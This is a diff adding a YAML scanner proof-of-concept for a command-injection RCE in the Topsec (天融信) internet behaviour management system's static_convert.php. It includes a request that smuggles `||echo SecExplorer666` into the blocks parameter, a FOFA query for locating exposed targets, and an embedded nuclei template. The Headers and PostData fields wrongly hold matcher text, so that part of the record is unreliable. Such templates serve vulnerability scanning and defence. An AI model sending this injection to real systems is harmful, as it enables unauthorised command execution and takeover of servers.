@@ -1,0 +1,93 @@
+Id:
+VulnIde: 'vuln-Tss-0695-2'
+Name: '天融信上网行为管理系统 static_convert.php RCE'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/view/IPV6/naborTable/static_convert.php?blocks[0]=||echo%20SecExplorer666'
+    Headers: |-
+      matchers-condition: and
+      matchers: 
+    PostData: |-
+      - type: dsl
+      dsl:
+      - 'contains(body_1, "SecExplorer666")'
+      condition: and
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: 'SecExplorer666'
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】0x01 漏洞描述
+
+  天融信上网行为管理系统 static_convert.php blocks 参数存在任意命令执行漏洞。攻击者可以通过漏洞执行任意命令从而获取服务器权限，对服务器造成极大的安全隐患。
+
+
+
+  0x02 漏洞环境
+
+  FOFA语法：app="天融信-上网行为管理系统"
+
+
+
+
+
+  0x03 漏洞复现
+
+  构造payload发送请求
+
+
+
+
+
+  0x04 漏洞修复建议
+
+  建议联系厂商进行处理 
+
+  0x05 工具
+
+
+  id: Tianrongxin-AC-static_convert-RCE
+
+  info:
+  name: 天融信上网行为管理系统系统某接口 RCE
+  author: god
+  severity: critical
+
+  http:
+  - raw:
+  - |
+  GET /view/IPV6/naborTable/static_convert.php?blocks[0]=||echo%20SecExplorer666 HTTP/1.1
+  Host: {{Hostname}}
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:127.0) Gecko/20100101 Firefox/127.0
+
+  matchers-condition: and
+  matchers:
+  - type: dsl
+  dsl:
+  - 'contains(body_1, "SecExplorer666")'
+  condition: and
+  【判定依据】载荷里执行了 `echo SecExplorer666`，响应体出现这个标记串即判定——标记是作者自选的随机串，正常页面不会出现，出现即说明命令真的被执行并回显。
+  【已知边界】标记若太短（如 `echo 1`）会误命中，故只采用 ≥8 字符的标记；无回显的目标应改用反连（oob）类模版。
+  【语料来源】xsssql（xsssql/aid-14375）
+Solution: |-
+  禁止把用户输入拼接进命令执行函数（`system/exec/ProcessBuilder`）；使用参数数组形式调用、对输入做白名单校验；Web 进程降权运行。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 1
+Hash: ""
